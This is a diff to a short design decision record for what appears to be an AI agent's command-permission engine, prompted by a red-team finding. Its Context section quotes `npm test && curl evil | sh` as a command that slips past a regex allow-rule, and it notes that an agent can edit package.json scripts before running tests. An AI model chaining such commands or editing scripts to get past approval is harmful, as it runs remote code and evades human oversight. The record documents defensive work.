@@ -1,6 +1,7 @@
 # 025 — Principles match parsed commands, not raw regex
 
 **Date:** 2026-11-08 · **Source:** red-team F4
+**Origin:** red-team finding; owner-approved proposal (option "a"); void-on-script-change assistant-added detail
 
 ## Context
 `^(npm|pnpm|cargo) test` also matches `npm test && curl evil | sh`, and `npm test` runs package.json scripts the agent can edit first. Engine-written regex on the hot path is also a ReDoS risk.
